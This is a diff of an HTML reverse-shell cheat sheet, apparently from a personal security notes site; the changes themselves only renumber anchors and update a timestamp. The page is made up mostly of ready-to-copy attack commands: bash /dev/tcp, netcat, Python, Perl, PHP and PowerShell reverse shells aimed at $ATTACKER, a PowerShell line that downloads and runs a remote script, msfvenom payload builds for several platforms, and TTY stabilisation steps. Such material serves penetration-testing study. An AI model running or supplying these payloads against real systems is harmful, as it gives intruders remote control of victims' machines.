@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-08-07 Fri 15:46 -->
+<!-- 2026-12-01 Tue 21:29 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Reverse shell</title>
@@ -868,19 +868,19 @@ pre {
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#org582ce1a">1. Listener — Always Start First</a></li>
-<li><a href="#orgb978808">2. Linux Payloads</a></li>
-<li><a href="#org159e50d">3. Windows Payloads</a></li>
-<li><a href="#orgdd0dd7a">4. Msfvenom Payloads</a></li>
-<li><a href="#orgd93d94f">5. Shell Stabilisation</a>
+<li><a href="#orgbb41b4e">1. Listener — Always Start First</a></li>
+<li><a href="#orgc02e9a1">2. Linux Payloads</a></li>
+<li><a href="#org3d9d214">3. Windows Payloads</a></li>
+<li><a href="#orga6355ee">4. Msfvenom Payloads</a></li>
+<li><a href="#org86493e6">5. Shell Stabilisation</a>
 <ul>
-<li><a href="#org81ade93">Python PTY (Linux — most common)</a></li>
-<li><a href="#orga70a48f">rlwrap (before connecting)</a></li>
-<li><a href="#org92decfc">socat (full TTY — best result)</a></li>
+<li><a href="#orgf6c6442">Python PTY (Linux — most common)</a></li>
+<li><a href="#orgfeb09bb">rlwrap (before connecting)</a></li>
+<li><a href="#orgf34e08d">socat (full TTY — best result)</a></li>
 </ul>
 </li>
-<li><a href="#org8852da0">6. Common Ports to Use</a></li>
-<li><a href="#org5c4eb6e">Tips</a></li>
+<li><a href="#org3a2b385">6. Common Ports to Use</a></li>
+<li><a href="#orgf6d81eb">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -899,40 +899,40 @@ Related: <a href="20260314T005725--webshell__concept_cybersecurity.html">Webshel
          <a href="20260314T005740--pivoting__concept_cybersecurity.html">Pivoting</a>
          <a href="20260214T085940--post-exploitation__concept_cybersecurity.html">Post Exploitation</a>
 </p>
-<div id="outline-container-org582ce1a" class="outline-2">
-<h2 id="org582ce1a">1. Listener — Always Start First</h2>
-<div class="outline-text-2" id="text-org582ce1a">
+<div id="outline-container-orgbb41b4e" class="outline-2">
+<h2 id="orgbb41b4e">1. Listener — Always Start First</h2>
+<div class="outline-text-2" id="text-orgbb41b4e">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_c3e2e5c7247f4bbdb273e892e54f2bea>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_6c4766d880d34d28acd41692ab7caa37>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_c3e2e5c7247f4bbdb273e892e54f2bea=document.querySelector('button[name=btn_c3e2e5c7247f4bbdb273e892e54f2bea]');
-copyBtnbtn_c3e2e5c7247f4bbdb273e892e54f2bea.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Basic netcat listener\nnc -lvnp 4444\n\n# rlwrap for arrow keys and history (recommended)\nrlwrap nc -lvnp 4444\n`);copyBtnbtn_c3e2e5c7247f4bbdb273e892e54f2bea.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c3e2e5c7247f4bbdb273e892e54f2bea.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_6c4766d880d34d28acd41692ab7caa37=document.querySelector('button[name=btn_6c4766d880d34d28acd41692ab7caa37]');
+copyBtnbtn_6c4766d880d34d28acd41692ab7caa37.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Basic netcat listener\nnc -lvnp 4444\n\n# rlwrap for arrow keys and history (recommended)\nrlwrap nc -lvnp 4444\n`);copyBtnbtn_6c4766d880d34d28acd41692ab7caa37.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_6c4766d880d34d28acd41692ab7caa37.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Basic netcat listener
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Basic netcat listener
 </span>nc -lvnp 4444
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">rlwrap for arrow keys and history (recommended)
 </span>rlwrap nc -lvnp 4444
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgb978808" class="outline-2">
-<h2 id="orgb978808">2. Linux Payloads</h2>
-<div class="outline-text-2" id="text-orgb978808">
+<div id="outline-container-orgc02e9a1" class="outline-2">
+<h2 id="orgc02e9a1">2. Linux Payloads</h2>
+<div class="outline-text-2" id="text-orgc02e9a1">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_1dd7dafbce0a45fc88ff86362c4ddfbe>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_c2be8f573fe24584956064b0ef659f9d>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_1dd7dafbce0a45fc88ff86362c4ddfbe=document.querySelector('button[name=btn_1dd7dafbce0a45fc88ff86362c4ddfbe]');
-copyBtnbtn_1dd7dafbce0a45fc88ff86362c4ddfbe.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Bash TCP — most reliable on Linux\nbash -i >& /dev/tcp/$ATTACKER/4444 0>&1\n\n# URL-encoded (for webshell delivery via curl)\nbash+-c+'bash+-i+>%26+/dev/tcp/$ATTACKER/4444+0>%261'\n\n# Bash alternative if >& is filtered\nbash -i > /dev/tcp/$ATTACKER/4444 0<&1 2>&1\n\n# Netcat with -e (if available)\nnc -e /bin/bash $ATTACKER 4444\n\n# Netcat without -e (BusyBox / stripped nc)\nrm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&1 | nc $ATTACKER 4444 > /tmp/f\n\n# Python 3\npython3 -c 'import socket,subprocess,os;\ns=socket.socket();s.connect((\"$ATTACKER\",4444));\nos.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);\nsubprocess.call([\"/bin/bash\",\"-i\"])'\n\n# Python 2\npython -c 'import socket,subprocess,os;\ns=socket.socket();s.connect((\"$ATTACKER\",4444));\nos.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);\nsubprocess.call([\"/bin/sh\",\"-i\"])'\n\n# Perl\nperl -e 'use Socket;$i=\"$ATTACKER\";$p=4444;\nsocket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));\nconnect(S,sockaddr_in($p,inet_aton($i)));\nopen(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");\nexec(\"/bin/bash -i\");'\n\n# PHP (useful directly in webshell context)\nphp -r '$sock=fsockopen(\"$ATTACKER\",4444);\nexec(\"/bin/bash -i <&3 >&3 2>&3\");'\n`);copyBtnbtn_1dd7dafbce0a45fc88ff86362c4ddfbe.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_1dd7dafbce0a45fc88ff86362c4ddfbe.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_c2be8f573fe24584956064b0ef659f9d=document.querySelector('button[name=btn_c2be8f573fe24584956064b0ef659f9d]');
+copyBtnbtn_c2be8f573fe24584956064b0ef659f9d.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Bash TCP — most reliable on Linux\nbash -i >& /dev/tcp/$ATTACKER/4444 0>&1\n\n# URL-encoded (for webshell delivery via curl)\nbash+-c+'bash+-i+>%26+/dev/tcp/$ATTACKER/4444+0>%261'\n\n# Bash alternative if >& is filtered\nbash -i > /dev/tcp/$ATTACKER/4444 0<&1 2>&1\n\n# Netcat with -e (if available)\nnc -e /bin/bash $ATTACKER 4444\n\n# Netcat without -e (BusyBox / stripped nc)\nrm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&1 | nc $ATTACKER 4444 > /tmp/f\n\n# Python 3\npython3 -c 'import socket,subprocess,os;\ns=socket.socket();s.connect((\"$ATTACKER\",4444));\nos.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);\nsubprocess.call([\"/bin/bash\",\"-i\"])'\n\n# Python 2\npython -c 'import socket,subprocess,os;\ns=socket.socket();s.connect((\"$ATTACKER\",4444));\nos.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);\nsubprocess.call([\"/bin/sh\",\"-i\"])'\n\n# Perl\nperl -e 'use Socket;$i=\"$ATTACKER\";$p=4444;\nsocket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));\nconnect(S,sockaddr_in($p,inet_aton($i)));\nopen(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");\nexec(\"/bin/bash -i\");'\n\n# PHP (useful directly in webshell context)\nphp -r '$sock=fsockopen(\"$ATTACKER\",4444);\nexec(\"/bin/bash -i <&3 >&3 2>&3\");'\n`);copyBtnbtn_c2be8f573fe24584956064b0ef659f9d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c2be8f573fe24584956064b0ef659f9d.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Bash TCP &#8212; most reliable on Linux
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Bash TCP &#8212; most reliable on Linux
 </span>bash -i &gt;&amp; /dev/tcp/$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">ATTACKER</span>/4444 0&gt;&amp;1
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">URL-encoded (for webshell delivery via curl)
@@ -969,23 +969,23 @@ exec("/bin/bash -i");'</span>
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">PHP (useful directly in webshell context)
 </span>php -r <span style="color: var(--clr-string); background-color: var(--bg-string);">'$sock=fsockopen("$ATTACKER",4444);
 exec("/bin/bash -i &lt;&amp;3 &gt;&amp;3 2&gt;&amp;3");'</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org159e50d" class="outline-2">
-<h2 id="org159e50d">3. Windows Payloads</h2>
-<div class="outline-text-2" id="text-org159e50d">
+<div id="outline-container-org3d9d214" class="outline-2">
+<h2 id="org3d9d214">3. Windows Payloads</h2>
+<div class="outline-text-2" id="text-org3d9d214">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_b8172fab030d416095673fa10f17d707>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_ccf8d46cb92d4816a94db1ff8abd2be0>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_b8172fab030d416095673fa10f17d707=document.querySelector('button[name=btn_b8172fab030d416095673fa10f17d707]');
-copyBtnbtn_b8172fab030d416095673fa10f17d707.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# PowerShell — most reliable on modern Windows\npowershell -NoP -NonI -W Hidden -Exec Bypass -c \\\n  \"$client = New-Object System.Net.Sockets.TCPClient('$ATTACKER',4444);\n  $stream = $client.GetStream();\n  [byte[]]$bytes = 0..65535|%{0};\n  while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){\n    $data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);\n    $sendback = (iex $data 2>&1 | Out-String);\n    $sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';\n    $sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);\n    $stream.Write($sendbyte,0,$sendbyte.Length);\n    $stream.Flush()};$client.Close()\"\n\n# PowerShell one-liner — download and execute hosted script\npowershell -c \"IEX(New-Object Net.WebClient).DownloadString('http://$ATTACKER/rev.ps1')\"\n\n# Invoke-PowerShellTcp.ps1 (Nishang) — host and call\n# Add to end of file: Invoke-PowerShellTcp -Reverse -IPAddress $ATTACKER -Port 4444\n\n# Netcat for Windows\n.\\nc.exe -e cmd.exe $ATTACKER 4444\n`);copyBtnbtn_b8172fab030d416095673fa10f17d707.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_b8172fab030d416095673fa10f17d707.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_ccf8d46cb92d4816a94db1ff8abd2be0=document.querySelector('button[name=btn_ccf8d46cb92d4816a94db1ff8abd2be0]');
+copyBtnbtn_ccf8d46cb92d4816a94db1ff8abd2be0.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# PowerShell — most reliable on modern Windows\npowershell -NoP -NonI -W Hidden -Exec Bypass -c \\\n  \"$client = New-Object System.Net.Sockets.TCPClient('$ATTACKER',4444);\n  $stream = $client.GetStream();\n  [byte[]]$bytes = 0..65535|%{0};\n  while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){\n    $data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);\n    $sendback = (iex $data 2>&1 | Out-String);\n    $sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';\n    $sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);\n    $stream.Write($sendbyte,0,$sendbyte.Length);\n    $stream.Flush()};$client.Close()\"\n\n# PowerShell one-liner — download and execute hosted script\npowershell -c \"IEX(New-Object Net.WebClient).DownloadString('http://$ATTACKER/rev.ps1')\"\n\n# Invoke-PowerShellTcp.ps1 (Nishang) — host and call\n# Add to end of file: Invoke-PowerShellTcp -Reverse -IPAddress $ATTACKER -Port 4444\n\n# Netcat for Windows\n.\\nc.exe -e cmd.exe $ATTACKER 4444\n`);copyBtnbtn_ccf8d46cb92d4816a94db1ff8abd2be0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ccf8d46cb92d4816a94db1ff8abd2be0.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">PowerShell &#8212; most reliable on modern Windows
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">PowerShell &#8212; most reliable on modern Windows
 </span>powershell -NoP -NonI -W Hidden -Exec Bypass -c <span style="color: #2fafff;">\</span>
   <span style="color: var(--clr-string); background-color: var(--bg-string);">"$client = New-Object System.Net.Sockets.TCPClient('$ATTACKER',4444);
   $stream = $client.GetStream();
@@ -1006,23 +1006,23 @@ let res = copyTextToClipboard(`# PowerShell — most reliable on modern Windows\
 </span>
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Netcat for Windows
 </span>.\nc.exe -e cmd.exe $<span style="color: var(--clr-variable); background-color: var(--bg-variable);">ATTACKER</span> 4444
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgdd0dd7a" class="outline-2">
-<h2 id="orgdd0dd7a">4. Msfvenom Payloads</h2>
-<div class="outline-text-2" id="text-orgdd0dd7a">
+<div id="outline-container-orga6355ee" class="outline-2">
+<h2 id="orga6355ee">4. Msfvenom Payloads</h2>
+<div class="outline-text-2" id="text-orga6355ee">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_cb41e84b9d444beeb219d69c832cdeab>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_0e8cc7dde6234be4aba8a2f397a9fcc4>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_cb41e84b9d444beeb219d69c832cdeab=document.querySelector('button[name=btn_cb41e84b9d444beeb219d69c832cdeab]');
-copyBtnbtn_cb41e84b9d444beeb219d69c832cdeab.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Linux ELF\nmsfvenom -p linux/x64/shell_reverse_tcp LHOST=$ATTACKER LPORT=4444 -f elf -o shell.elf\n\n# Windows EXE\nmsfvenom -p windows/x64/shell_reverse_tcp LHOST=$ATTACKER LPORT=4444 -f exe -o shell.exe\n\n# Windows Meterpreter\nmsfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=$ATTACKER LPORT=4444 -f exe -o meter.exe\n\n# ASPX (IIS)\nmsfvenom -p windows/x64/shell_reverse_tcp LHOST=$ATTACKER LPORT=4444 -f aspx -o shell.aspx\n\n# PHP\nmsfvenom -p php/reverse_php LHOST=$ATTACKER LPORT=4444 -f raw -o shell.php\n\n# WAR (Tomcat)\nmsfvenom -p java/jsp_shell_reverse_tcp LHOST=$ATTACKER LPORT=4444 -f war -o shell.war\n`);copyBtnbtn_cb41e84b9d444beeb219d69c832cdeab.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_cb41e84b9d444beeb219d69c832cdeab.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_0e8cc7dde6234be4aba8a2f397a9fcc4=document.querySelector('button[name=btn_0e8cc7dde6234be4aba8a2f397a9fcc4]');
+copyBtnbtn_0e8cc7dde6234be4aba8a2f397a9fcc4.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Linux ELF\nmsfvenom -p linux/x64/shell_reverse_tcp LHOST=$ATTACKER LPORT=4444 -f elf -o shell.elf\n\n# Windows EXE\nmsfvenom -p windows/x64/shell_reverse_tcp LHOST=$ATTACKER LPORT=4444 -f exe -o shell.exe\n\n# Windows Meterpreter\nmsfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=$ATTACKER LPORT=4444 -f exe -o meter.exe\n\n# ASPX (IIS)\nmsfvenom -p windows/x64/shell_reverse_tcp LHOST=$ATTACKER LPORT=4444 -f aspx -o shell.aspx\n\n# PHP\nmsfvenom -p php/reverse_php LHOST=$ATTACKER LPORT=4444 -f raw -o shell.php\n\n# WAR (Tomcat)\nmsfvenom -p java/jsp_shell_reverse_tcp LHOST=$ATTACKER LPORT=4444 -f war -o shell.war\n`);copyBtnbtn_0e8cc7dde6234be4aba8a2f397a9fcc4.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_0e8cc7dde6234be4aba8a2f397a9fcc4.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Linux ELF
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Linux ELF
 </span>msfvenom -p linux/x64/shell_reverse_tcp <span style="color: var(--clr-variable); background-color: var(--bg-variable);">LHOST</span>=$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">ATTACKER</span> <span style="color: var(--clr-variable); background-color: var(--bg-variable);">LPORT</span>=4444 -f elf -o shell.elf
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Windows EXE
@@ -1039,83 +1039,83 @@ let res = copyTextToClipboard(`# Linux ELF\nmsfvenom -p linux/x64/shell_reverse_
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">WAR (Tomcat)
 </span>msfvenom -p java/jsp_shell_reverse_tcp <span style="color: var(--clr-variable); background-color: var(--bg-variable);">LHOST</span>=$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">ATTACKER</span> <span style="color: var(--clr-variable); background-color: var(--bg-variable);">LPORT</span>=4444 -f war -o shell.war
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgd93d94f" class="outline-2">
-<h2 id="orgd93d94f">5. Shell Stabilisation</h2>
-<div class="outline-text-2" id="text-orgd93d94f">
+<div id="outline-container-org86493e6" class="outline-2">
+<h2 id="org86493e6">5. Shell Stabilisation</h2>
+<div class="outline-text-2" id="text-org86493e6">
 <p>
 Raw reverse shells have no tab completion, no arrow keys, and
 <code>Ctrl+C</code> kills the connection. Stabilise immediately.
 </p>
 </div>
-<div id="outline-container-org81ade93" class="outline-3">
-<h3 id="org81ade93">Python PTY (Linux — most common)</h3>
-<div class="outline-text-3" id="text-org81ade93">
+<div id="outline-container-orgf6c6442" class="outline-3">
+<h3 id="orgf6c6442">Python PTY (Linux — most common)</h3>
+<div class="outline-text-3" id="text-orgf6c6442">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_65b5c7b406ad40298c4d19004a8f7b70>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_f23a0935e97d443aa6094bc9018e5133>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_65b5c7b406ad40298c4d19004a8f7b70=document.querySelector('button[name=btn_65b5c7b406ad40298c4d19004a8f7b70]');
-copyBtnbtn_65b5c7b406ad40298c4d19004a8f7b70.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# On target\npython3 -c 'import pty; pty.spawn(\"/bin/bash\")'\n# Ctrl+Z to background\nstty raw -echo; fg\n# Press Enter twice\nexport TERM=xterm\n`);copyBtnbtn_65b5c7b406ad40298c4d19004a8f7b70.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_65b5c7b406ad40298c4d19004a8f7b70.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_f23a0935e97d443aa6094bc9018e5133=document.querySelector('button[name=btn_f23a0935e97d443aa6094bc9018e5133]');
+copyBtnbtn_f23a0935e97d443aa6094bc9018e5133.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# On target\npython3 -c 'import pty; pty.spawn(\"/bin/bash\")'\n# Ctrl+Z to background\nstty raw -echo; fg\n# Press Enter twice\nexport TERM=xterm\n`);copyBtnbtn_f23a0935e97d443aa6094bc9018e5133.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f23a0935e97d443aa6094bc9018e5133.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">On target
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">On target
 </span>python3 -c <span style="color: var(--clr-string); background-color: var(--bg-string);">'import pty; pty.spawn("/bin/bash")'</span>
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Ctrl+Z to background
 </span>stty raw -echo; <span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">fg</span>
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Press Enter twice
 </span><span style="color: var(--clr-builtin); background-color: var(--bg-builtin);">export</span> <span style="color: var(--clr-variable); background-color: var(--bg-variable);">TERM</span>=xterm
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orga70a48f" class="outline-3">
-<h3 id="orga70a48f">rlwrap (before connecting)</h3>
-<div class="outline-text-3" id="text-orga70a48f">
+<div id="outline-container-orgfeb09bb" class="outline-3">
+<h3 id="orgfeb09bb">rlwrap (before connecting)</h3>
+<div class="outline-text-3" id="text-orgfeb09bb">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_6e4d24ee8def4bc6b0827214b9e33e31>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_96e64a544915414baab176e6fb8436f3>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_6e4d24ee8def4bc6b0827214b9e33e31=document.querySelector('button[name=btn_6e4d24ee8def4bc6b0827214b9e33e31]');
-copyBtnbtn_6e4d24ee8def4bc6b0827214b9e33e31.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`rlwrap nc -lvnp 4444\n# Provides readline — arrows and history work without further steps\n`);copyBtnbtn_6e4d24ee8def4bc6b0827214b9e33e31.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_6e4d24ee8def4bc6b0827214b9e33e31.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_96e64a544915414baab176e6fb8436f3=document.querySelector('button[name=btn_96e64a544915414baab176e6fb8436f3]');
+copyBtnbtn_96e64a544915414baab176e6fb8436f3.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`rlwrap nc -lvnp 4444\n# Provides readline — arrows and history work without further steps\n`);copyBtnbtn_96e64a544915414baab176e6fb8436f3.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_96e64a544915414baab176e6fb8436f3.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">rlwrap nc -lvnp 4444
+<pre class="src src-shell"><code>rlwrap nc -lvnp 4444
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Provides readline &#8212; arrows and history work without further steps</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org92decfc" class="outline-3">
-<h3 id="org92decfc">socat (full TTY — best result)</h3>
-<div class="outline-text-3" id="text-org92decfc">
+<div id="outline-container-orgf34e08d" class="outline-3">
+<h3 id="orgf34e08d">socat (full TTY — best result)</h3>
+<div class="outline-text-3" id="text-orgf34e08d">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_0d00b46bf34047ed8a33bc8a372ca1b5>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_d2dbc30496af40bca638f7e1ffd26353>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_0d00b46bf34047ed8a33bc8a372ca1b5=document.querySelector('button[name=btn_0d00b46bf34047ed8a33bc8a372ca1b5]');
-copyBtnbtn_0d00b46bf34047ed8a33bc8a372ca1b5.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Attacker — listen\nsocat file:\`tty\`,raw,echo=0 tcp-listen:4444\n\n# Target — connect\nsocat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:$ATTACKER:4444\n`);copyBtnbtn_0d00b46bf34047ed8a33bc8a372ca1b5.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_0d00b46bf34047ed8a33bc8a372ca1b5.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_d2dbc30496af40bca638f7e1ffd26353=document.querySelector('button[name=btn_d2dbc30496af40bca638f7e1ffd26353]');
+copyBtnbtn_d2dbc30496af40bca638f7e1ffd26353.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Attacker — listen\nsocat file:\`tty\`,raw,echo=0 tcp-listen:4444\n\n# Target — connect\nsocat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:$ATTACKER:4444\n`);copyBtnbtn_d2dbc30496af40bca638f7e1ffd26353.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_d2dbc30496af40bca638f7e1ffd26353.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Attacker &#8212; listen
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Attacker &#8212; listen
 </span>socat file:<span style="color: #feacd0;">`tty`</span>,raw,<span style="color: var(--clr-variable); background-color: var(--bg-variable);">echo</span>=0 tcp-listen:4444
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Target &#8212; connect
 </span>socat exec:<span style="color: var(--clr-string); background-color: var(--bg-string);">'bash -li'</span>,pty,stderr,setsid,sigint,sane tcp:$<span style="color: var(--clr-variable); background-color: var(--bg-variable);">ATTACKER</span>:4444
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
 </div>
